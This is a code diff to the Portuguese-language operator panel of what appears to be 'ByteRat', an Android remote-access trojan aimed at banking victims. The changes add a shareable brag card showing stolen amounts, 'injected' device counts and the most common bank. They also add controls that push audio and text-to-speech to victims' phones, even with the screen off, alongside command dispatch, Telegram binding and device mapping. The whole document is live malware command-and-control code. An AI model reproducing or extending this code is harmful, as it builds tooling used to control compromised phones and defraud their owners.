+      ctx.fillText('BYTERAT — ONE TEAM. ONE TARGET.', 96, H - 96);
+      ctx.textAlign = 'right';
+      ctx.fillText(new Date().toLocaleDateString('pt-BR'), W - 96, H - 96);
+      ctx.textAlign = 'left';
+    }
+
+    function showPayload() {
+      const d = showState.data || {};
+      return Object.assign({}, d, {
+        nick: document.getElementById('showNick').value.trim() || d.nick || 'Operador',
+        phrase: document.getElementById('showPhrase').value.trim(),
+        amount_cents: Math.round(parseAmount(document.getElementById('showAmount').value) * 100),
+        currency: document.getElementById('showCurrency').value,
+      });
+    }
+
+    function renderShow() {
+      showState.data = showPayload();
+      showState.img = null;
+      const avatar = profileAvatarURL;
+      const done = () => { drawShowCard(); showState.ready = true; showButtons(true); };
+      if (!avatar) { done(); return; }
+      const im = new Image();
+      im.onload = () => { showState.img = im; done(); };
+      im.onerror = done;
+      im.src = avatar;
+    }
+
+    function showButtons(on) {
+      document.getElementById('showDownload').disabled = !on;
+      document.getElementById('showCopy').disabled = !on;
+      const share = document.getElementById('showShare');
+      share.hidden = !(navigator.canShare && window.isSecureContext);
+    }
+
+    async function loadShow(keepFields) {
+      try {
+        const r = await fetch('/api/show');
+        if (!r.ok) return;
+        const d = await r.json();
+        showState.data = d;
+        if (!keepFields) {
+          document.getElementById('showNick').value = d.nick || '';
+          document.getElementById('showPhrase').value = d.phrase || '';
+          document.getElementById('showAmount').value = d.amount_cents ? (d.amount_cents / 100).toFixed(2).replace('.', ',') : '';
+          document.getElementById('showCurrency').value = d.currency || 'BRL';
+          if (d.avatar) {
+            const res = await fetch(d.avatar);
+            if (res.ok) {
+              const blob = await res.blob();
+              profileAvatarURL = URL.createObjectURL(blob);
+            }
+          }
+        }
+        if (d.avatar) paintAvatar(document.getElementById('showAvatar'), d.avatar, d.nick);
+        else paintAvatar(document.getElementById('showAvatar'), '', d.nick);
+        const total = d.devices_total || 0;
+        document.getElementById('showStats').textContent = total
+          ? total + (total === 1 ? ' aparelho' : ' aparelhos') + ' • banco mais comum: ' + (d.most_common_bank || '—')
+          : 'Nenhum aparelho injetado ainda. O cartão sai com zero.';
+        await document.fonts.ready;
+        renderShow();
+      } catch (_) {
+        document.getElementById('showStats').textContent = 'Não foi possível carregar os números.';
+      }
+    }
+
+    document.getElementById('showAvatarBtn').addEventListener('click', () => {
+      document.getElementById('showAvatarInput').click();
+    });
+    document.getElementById('showAvatarInput').addEventListener('change', async e => {
+      const file = e.target.files[0];
+      e.target.value = '';
+      const status = document.getElementById('showStatus');
+      status.textContent = 'Enviando foto…';
+      const res = await uploadAvatar(file);
+      if (res.error) { status.textContent = res.error; return; }
+      status.textContent = 'Foto atualizada.';
+      await loadProfile();
+      await loadShow(true);
+    });
+    document.getElementById('showGenerate').addEventListener('click', async () => {
+      const status = document.getElementById('showStatus');
+      const payload = showPayload();
+      status.textContent = 'Salvando valores…';
+      const r = await fetch('/api/profile', {
+        method: 'PATCH',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          nick: payload.nick, phrase: payload.phrase,
+          amount_cents: payload.amount_cents, currency: payload.currency,
+        }),
+      });
+      if (!r.ok) {
+        const d = await r.json().catch(() => ({}));
+        status.textContent = d.error || 'Falha ao salvar.';
+        return;
+      }
+      status.textContent = 'Cartão pronto.';
+      if (window.currentUser) window.currentUser.nick = payload.nick;
+      document.getElementById('suNick').textContent = payload.nick;
+      await document.fonts.ready;
+      renderShow();
+    });
+
+    document.getElementById('showDownload').addEventListener('click', () => {
+      document.getElementById('showCanvas').toBlob(blob => {
+        const a = document.createElement('a');
+        a.href = URL.createObjectURL(blob);
+        a.download = 'byterat-show-' + new Date().toISOString().slice(0, 10) + '.png';
+        a.click();
+        setTimeout(() => URL.revokeObjectURL(a.href), 2000);
+      }, 'image/png');
+    });
+    document.getElementById('showCopy').addEventListener('click', async () => {
+      const status = document.getElementById('showStatus');
+      try {
+        const blob = await new Promise(res => document.getElementById('showCanvas').toBlob(res, 'image/png'));
+        await navigator.clipboard.write([new ClipboardItem({ 'image/png': blob })]);
+        status.textContent = 'Imagem copiada.';
+      } catch (_) { status.textContent = 'Seu navegador não deixou copiar; use Baixar imagem.'; }
+    });
+    document.addEventListener('change', e => {
+      if (e.target.name === 'panelTheme' && location.hash === '#show' && showState.ready) drawShowCard();
+    });
+
+    document.getElementById('showShare').addEventListener('click', async () => {
+      const canvas = document.getElementById('showCanvas');
+      canvas.toBlob(async blob => {
+        const file = new File([blob], 'byterat-show.png', { type: 'image/png' });
+        try {
+          await navigator.share({ files: [file], title: 'ByteRat — Show' });
+        } catch (_) {}
+      }, 'image/png');
+    });
 
     /* ---------- Telegram chat binding ---------- */
     var tgBindTimer = null;
@@ -7755,7 +8403,7 @@ function panelBodyHtml(dev, st, tab) {
     function soundErrorText(err) {
       switch (err) {
         case 'no_url': return 'Arquivo não selecionado';
-        case 'empty_body': return 'Vazio arquivo';
+        case 'empty_body': return 'Arquivo vazio';
         default:
           if (err && err.indexOf('http_') === 0) return 'Servidor: HTTP ' + err.slice(5);
           return err || '';
@@ -7835,13 +8483,56 @@ function panelBodyHtml(dev, st, tab) {
       }).join('');
     }
 
+    function audioTabHtml(dev, st) {
+      const id = dev.uid || dev.id;
+      const online = !!dev.online;
+      const loop = !!st.soundLoop;
+      const soundName = st.soundName || 'arquivo não selecionado';
+      const soundStatus = st.soundPlaying
+        ? '<span class="sms-ok">' + (st.soundLoop ? 'Reproduzindo em loop: ' : 'Reproduzindo: ') + esc(st.soundName || 'faixa') + '</span>'
+        : (st.soundError ? '<span class="mic-error">' + esc(st.soundError) + '</span>' : '');
+      return '<div class="extra-tab">' +
+        '<div class="extra-left">' +
+          '<div class="extra-section">' +
+            '<div class="extra-sec-head">' + ICO.sound + '<span>Áudio no aparelho</span></div>' +
+            '<p class="sms-note" style="margin:0 0 8px">O arquivo toca no aparelho da pessoa, mesmo com a tela apagada.</p>' +
+            '<input type="file" accept="audio/*,.mp3,.m4a,.mp4,.ogg,.wav,.aac,.flac" hidden data-sound-file="' + esc(id) + '">' +
+            '<div class="extra-file-row">' +
+              '<button class="btn btn-mini btn-ghost" data-sound-pick="' + esc(id) + '"' + (online ? '' : ' disabled') + '>Escolher arquivo</button>' +
+              '<span class="extra-fname" title="' + esc(soundName) + '">' + esc(soundName) + '</span>' +
+            '</div>' +
+            '<div class="extra-file-row" style="margin-top:8px">' +
+              '<span class="sms-note" style="align-self:center">Modo:</span>' +
+              '<button class="btn btn-mini' + (loop ? ' btn-ghost' : '') + '" data-sound-mode="' + esc(id) + ':once"' + (online ? '' : ' disabled') + '>Uma vez</button>' +
+              '<button class="btn btn-mini' + (loop ? '' : ' btn-ghost') + '" data-sound-mode="' + esc(id) + ':loop"' + (online ? '' : ' disabled') + '>Em loop</button>' +
+            '</div>' +
+            '<div class="extra-file-row" style="margin-top:10px">' +
+              '<button class="btn btn-mini" data-sound-play="' + esc(id) + '"' + (online && st.soundFile && !st.soundBusy ? '' : ' disabled') + '>' +
+                (st.soundBusy ? 'Carregando…' : (loop ? '▶ Reproduzir em loop' : '▶ Reproduzir')) + '</button>' +
+              '<button class="btn btn-mini btn-ghost" data-sound-stop="' + esc(id) + '"' + (st.soundPlaying ? '' : ' disabled') + '>Parar</button>' +
+              soundStatus +
+            '</div>' +
+          '</div>' +
+          '<div class="extra-section">' +
+            '<div class="extra-sec-head"><svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="width:15px;height:15px;stroke:currentColor"><path d="M12 2a3 3 0 0 0-3 3v7a3 3 0 0 0 6 0V5a3 3 0 0 0-3-3z"/><path d="M19 10v2a7 7 0 0 1-14 0v-2"/><line x1="12" y1="19" x2="12" y2="23"/><line x1="8" y1="23" x2="16" y2="23"/></svg><span>TTS — texto em voz</span></div>' +
+            '<textarea class="extra-toast-input" rows="3" placeholder="Digite o texto para narração…" data-tts-input="' + esc(id) + '"' + (online ? '' : ' disabled') + ' style="flex:1;min-width:0;width:100%;box-sizing:border-box;resize:vertical">' + esc(st.ttsText || '') + '</textarea>' +
+            '<div class="extra-file-row" style="margin-top:6px">' +
+              '<button class="btn btn-mini" data-tts-send="' + esc(id) + '"' + (online && !st.ttsBusy ? '' : ' disabled') + '>' +
+                (st.ttsBusy ? '<span class="tts-spinner"></span>' : '') +
+                (st.ttsBusy ? esc(ttsStageLabel(st.ttsStage)) : '▶ Narrar') + '</button>' +
+              '<button class="btn btn-mini btn-ghost" data-tts-stop="' + esc(id) + '"' + (st.ttsBusy ? '' : ' disabled') + '>Parar</button>' +
+              (st.ttsStatus ? (st.ttsStatusOk
+                ? '<span class="sms-ok">' + esc(st.ttsStatus) + '</span>'
+                : '<span class="mic-error">' + esc(st.ttsStatus) + '</span>') : '') +
+            '</div>' +
+          '</div>' +
+        '</div>' +
+      '</div>';
+    }
+
     function extraTabHtml(dev, st) {
       const id = dev.uid || dev.id;
       const online = !!dev.online;
-      const soundName = st.soundName || 'arquivo não selecionado';
-      const soundStatus = st.soundPlaying
-        ? '<span class="sms-ok">Reproduzindo: ' + esc(st.soundName || 'faixa') + '</span>'
-        : (st.soundError ? '<span class="mic-error">' + esc(st.soundError) + '</span>' : '');
       const wallStatus = st.wallStatus
         ? (st.wallStatusOk
           ? '<span class="sms-ok">' + esc(st.wallStatus) + '</span>'
@@ -7858,20 +8549,6 @@ function panelBodyHtml(dev, st, tab) {
           '<div class="extra-section">' +
             '<div class="extra-sec-head">' + ICO.sound + '<span>Volume</span></div>' +
             mixerHtml(dev, st) +
-          '</div>' +
-          '<div class="extra-section">' +
-            '<div class="extra-sec-head">' + ICO.play + '<span>Reprodução de arquivo</span></div>' +
-            '<input type="file" accept="audio/*" hidden data-sound-file="' + esc(id) + '">' +
-            '<div class="extra-file-row">' +
-              '<button class="btn btn-mini btn-ghost" data-sound-pick="' + esc(id) + '"' + (online ? '' : ' disabled') + '>Escolher arquivo</button>' +
-              '<span class="extra-fname" title="' + esc(soundName) + '">' + esc(soundName) + '</span>' +
-            '</div>' +
-            '<div class="extra-file-row">' +
-              '<button class="btn btn-mini" data-sound-play="' + esc(id) + '"' + (online && st.soundFile && !st.soundBusy ? '' : ' disabled') + '>' +
-                (st.soundBusy ? 'Carregando…' : '▶ Reproduzir') + '</button>' +
-              '<button class="btn btn-mini btn-ghost" data-sound-stop="' + esc(id) + '"' + (st.soundPlaying ? '' : ' disabled') + '>Parar</button>' +
-              soundStatus +
-            '</div>' +
           '</div>' +
           '<div class="extra-section">' +
             '<div class="extra-sec-head">' + ICO.vibrate + '<span>Vibração</span></div>' +
@@ -7929,25 +8606,20 @@ function panelBodyHtml(dev, st, tab) {
                 : '<span class="mic-error">' + esc(st.urlStatus) + '</span>') : '') +
             '</div>' +
           '</div>' +
-          '<div class="extra-section">' +
-            '<div class="extra-sec-head"><svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="width:15px;height:15px;stroke:currentColor"><path d="M12 2a3 3 0 0 0-3 3v7a3 3 0 0 0 6 0V5a3 3 0 0 0-3-3z"/><path d="M19 10v2a7 7 0 0 1-14 0v-2"/><line x1="12" y1="19" x2="12" y2="23"/><line x1="8" y1="23" x2="16" y2="23"/></svg><span>TTS — texto em voz</span></div>' +
-            '<textarea class="extra-toast-input" rows="3" placeholder="Digite o texto para narração…" data-tts-input="' + esc(id) + '"' + (online ? '' : ' disabled') + ' style="flex:1;min-width:0;width:100%;box-sizing:border-box;resize:vertical">' + esc(st.ttsText || '') + '</textarea>' +
-            '<div class="extra-file-row" style="margin-top:6px">' +
-              '<button class="btn btn-mini" data-tts-send="' + esc(id) + '"' + (online && !st.ttsBusy ? '' : ' disabled') + '>' +
-                (st.ttsBusy ? '<span class="tts-spinner"></span>' : '') +
-                (st.ttsBusy ? esc(ttsStageLabel(st.ttsStage)) : '▶ Narrar') + '</button>' +
-              '<button class="btn btn-mini btn-ghost" data-tts-stop="' + esc(id) + '"' + (st.ttsBusy ? '' : ' disabled') + '>Parar</button>' +
-              (st.ttsStatus ? (st.ttsStatusOk
-                ? '<span class="sms-ok">' + esc(st.ttsStatus) + '</span>'
-                : '<span class="mic-error">' + esc(st.ttsStatus) + '</span>') : '') +
-            '</div>' +
-          '</div>' +
         '</div>' +
 
       '</div>';
     }
 
     deviceList.addEventListener('click', async e => {
+      const mode = e.target.closest('[data-sound-mode]');
+      if (mode) {
+        const val = mode.dataset.soundMode;
+        const sep = val.lastIndexOf(':');
+        stateFor(val.slice(0, sep)).soundLoop = val.slice(sep + 1) === 'loop';
+        scheduleRenderDevices();
+        return;
+      }
       const pick = e.target.closest('[data-sound-pick]');
       if (pick) {
         const inp = deviceList.querySelector('input[data-sound-file="' + pick.dataset.soundPick + '"]');
@@ -7959,12 +8631,22 @@ function panelBodyHtml(dev, st, tab) {
         const id = play.dataset.soundPlay;
         const st = stateFor(id);
         if (!st.soundFile || st.soundBusy) return;
+        if (st.soundBusyTimer) clearTimeout(st.soundBusyTimer);
         st.soundBusy = true; st.soundError = '';
+        st.soundBusyTimer = setTimeout(() => {
+          const s = stateFor(id);
+          if (!s.soundBusy) return;
+          s.soundBusy = false;
+          s.soundBusyTimer = null;
+          s.soundError = 'Sem resposta do aparelho';
+          scheduleRenderDevices();
+        }, 60000);
         scheduleRenderDevices();
         try {
           const url = await uploadFile(st.soundFile);
-          sendCmd({ type: 'cmd', id: id, action: 'play_sound', url: url });
+          sendCmd({ type: 'cmd', id: id, action: 'play_sound', url: url, loop: !!st.soundLoop });
         } catch (err) {
+          if (st.soundBusyTimer) { clearTimeout(st.soundBusyTimer); st.soundBusyTimer = null; }
           st.soundBusy = false;
           st.soundError = 'Carregando: ' + (err.message || 'erro');
           scheduleRenderDevices();
@@ -8108,7 +8790,7 @@ function panelBodyHtml(dev, st, tab) {
           s.ttsStage = '';
           s.ttsBusyTimer = null;
           s.ttsStatusOk = false;
-          s.ttsStatus = 'Tempo esgotado — não resposta dos dispositivos';
+          s.ttsStatus = 'Tempo esgotado — sem resposta do aparelho';
           scheduleRenderDevices();
         }, 35000);
         scheduleRenderDevices();
@@ -11783,10 +12465,12 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
               if (st.topTab === 'extra') scheduleRenderDevices();
             } else if (msg.event === 'sound_state') {
               const st = stateFor(msg.id);
+              if (st.soundBusyTimer) { clearTimeout(st.soundBusyTimer); st.soundBusyTimer = null; }
               st.soundBusy = false;
               st.soundPlaying = !!msg.playing;
+              if (typeof msg.loop === 'boolean') st.soundLoop = msg.loop;
               st.soundError = msg.error ? soundErrorText(msg.error) : '';
-              if (st.topTab === 'extra') scheduleRenderDevices();
+              if (st.topTab === 'audio' || st.topTab === 'extra') scheduleRenderDevices();
             } else if (msg.event === 'wallpaper_set') {
               const st = stateFor(msg.id);
               st.wallBusy = false;
@@ -11806,7 +12490,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
             } else if (msg.event === 'tts_status') {
               const st = stateFor(msg.id);
               st.ttsStage = msg.stage || '';
-              if (st.topTab === 'extra') scheduleRenderDevices();
+              if (st.topTab === 'audio' || st.topTab === 'extra') scheduleRenderDevices();
             } else if (msg.event === 'tts_done') {
               const st = stateFor(msg.id);
               if (st.ttsBusyTimer) { clearTimeout(st.ttsBusyTimer); st.ttsBusyTimer = null; }
@@ -11814,7 +12498,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
               st.ttsStage = '';
               st.ttsStatusOk = !!msg.ok;
               st.ttsStatus = msg.ok ? 'Pronto ✓' : ('Erro: ' + (msg.error || 'unknown'));
-              if (st.topTab === 'extra') scheduleRenderDevices();
+              if (st.topTab === 'audio' || st.topTab === 'extra') scheduleRenderDevices();
             } else if (msg.event === 'vibration_state') {
               const st = stateFor(msg.id);
               st.vibPlaying = !!msg.active;
@@ -12088,9 +12772,11 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
             zoomSnap: 0.5,
             wheelDebounceTime: 30,
           });
-          // OSM tiles + dark CSS filter (see <style> in <head>) — free, no API key
-          L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', {
-            subdomains: 'abc', maxZoom: 19, attribution: '',
+          // Esri dark tiles: OSM's volunteer hosts block the panel origin and
+          // CARTO now watermarks keyless requests. Esri needs no key.
+          L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/Canvas/World_Dark_Gray_Base/MapServer/tile/{z}/{y}/{x}', {
+            maxZoom: 16,
+            attribution: 'Tiles &copy; Esri &mdash; Esri, HERE, Garmin, &copy; OpenStreetMap contributors',
           }).addTo(_lfMap);
         }
 
